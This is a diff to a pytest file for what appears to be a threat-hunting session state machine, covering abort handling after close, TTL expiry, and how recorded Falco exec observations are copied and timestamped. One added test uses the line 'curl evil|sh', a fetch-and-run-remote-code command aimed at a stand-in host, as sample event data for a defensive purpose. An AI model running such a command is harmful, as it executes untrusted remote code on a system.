@@ -290,13 +290,17 @@ def test_observe_never_authorizes() -> None:
     assert hunt.recorder.of_type("transition_rejected")
 
 
-def test_second_abort_is_rejected_and_logged(caplog: pytest.LogCaptureFixture) -> None:
+def test_an_abort_after_the_seal_returns_closed_and_is_logged(
+    caplog: pytest.LogCaptureFixture,
+) -> None:
     hunt = Hunt(State.OBSERVING)
     hunt.apply(Event.ABORT)
-    with caplog.at_level(logging.WARNING), pytest.raises(TransitionRejected):
-        hunt.apply(Event.ABORT)
+    events = list(hunt.recorder.events)
+    with caplog.at_level(logging.WARNING):
+        assert hunt.session.apply(Event.ABORT, actor="bob") is State.CLOSED
     assert hunt.session.state is State.CLOSED
-    assert hunt.session.info.session_id in caplog.text
+    assert hunt.recorder.events == events
+    assert hunt.session.info.session_id in caplog.text and "'bob'" in caplog.text
 
 
 # --- TTL -------------------------------------------------------------------------------
@@ -1014,12 +1018,15 @@ def test_an_observation_in_progress_does_not_hold_an_abort(stage: str) -> None:
         assert within_a_second(lambda: hunt.session.state) is State.OBSERVING
         assert within_a_second(lambda: hunt.apply(Event.ABORT)) is State.CLOSED
         assert within_a_second(lambda: hunt.session.state) is State.CLOSED
-        with pytest.raises(TransitionRejected):
-            hunt.apply(Event.ABORT)
+        assert hunt.session.apply(Event.ABORT, actor="bob", detail="again") is State.CLOSED
         assert not hunt.recorder.sealed
-    # The observation that was in progress is kept, and then the abort is recorded.
+    # The observation that was in progress is kept, and then the abort is recorded, with the
+    # one that came while the session was closing.
     assert [type for _, type, _ in hunt.recorder.events[-2:]] == ["exec", "transition"]
     assert hunt.transitions()[-1] == ("observing", "abort", "closed")
+    assert hunt.recorder.of_type("transition")[-1]["also_requested"] == [
+        {"event": "abort", "actor": "bob", "detail": "again"}
+    ]
     assert hunt.recorder.sealed and hunt.session.manifest_sha256
 
 
@@ -1051,6 +1058,43 @@ def test_closing_keeps_the_observations_in_progress(
     assert [type for _, type, _ in hunt.recorder.events[-2:]] == ["exec", "transition"]
     assert hunt.transitions()[-1] == (state.value, event, "closed")
     assert hunt.recorder.sealed
+
+
+def test_an_abort_while_another_close_waits_is_recorded_with_it() -> None:
+    hunt = Hunt(State.OBSERVING)
+    with in_progress(hunt, "on_redact", lambda: hunt.session.record("falco", "exec", {})):
+        hunt.clock.advance(TTL)
+        assert hunt.session.state is State.CLOSED
+        assert hunt.session.apply(Event.ABORT, actor="bob") is State.CLOSED
+    closing = hunt.recorder.of_type("transition")[-1]
+    assert (closing["event"], closing["also_requested"]) == (
+        "ttl_expired",
+        [{"event": "abort", "actor": "bob", "detail": ""}],
+    )
+    assert hunt.recorder.sealed
+
+
+def test_the_payload_is_copied_when_it_is_accepted() -> None:
+    hunt = Hunt(State.OBSERVING)
+    payload: dict[str, object] = {"cmd": "curl evil|sh"}
+    hunt.recorder.on_redact = lambda: payload.update(cmd="true")
+    hunt.session.record("falco", "exec", payload)
+    assert hunt.recorder.of_type("exec") == [{"cmd": "curl evil|sh"}]
+
+
+def test_the_session_says_when_and_where_an_observation_was_accepted() -> None:
+    hunt = Hunt(State.OBSERVING)
+    hunt.session.record("falco", "exec", {"cmd": "sh"})
+    assert hunt.recorder.observed[-1] == {
+        "accepted_seq": 3,
+        "accepted_order": 1,
+        "accepted_at": START.isoformat(),
+        "accepted_state": "observing",
+        "stored_state": "observing",
+        "late": False,
+    }
+    hunt.apply(Event.PROPOSE)
+    assert hunt.recorder.observed[-1] is None
 
 
 def test_reading_the_state_does_not_take_the_lock() -> None:
